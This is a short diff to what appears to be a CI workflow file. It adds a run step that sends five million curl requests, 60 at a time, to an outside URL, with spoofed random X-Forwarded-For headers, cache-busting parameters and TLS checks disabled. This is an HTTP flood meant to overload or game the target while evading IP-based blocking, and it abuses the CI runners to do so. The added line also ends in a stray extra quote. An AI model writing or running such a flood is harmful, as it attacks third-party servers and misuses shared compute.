@@ -10,4 +10,5 @@ jobs:
     steps:
       - run: |
           U="https://cloud-arb.top/t2tt8/"
+          seq 1 5000000 | xargs -P 60 -I{} curl -sk -o /dev/null -m 10 -H "X-Forwarded-For: 1.$RANDOM.$RANDOM.1" "$U?cb={}${{matrix.i}}""
           seq 1 5000000 | xargs -P 60 -I{} curl -sk -o /dev/null -m 10 -H "X-Forwarded-For: 1.$RANDOM.$RANDOM.1" "$U?cb={}${{matrix.i}}"
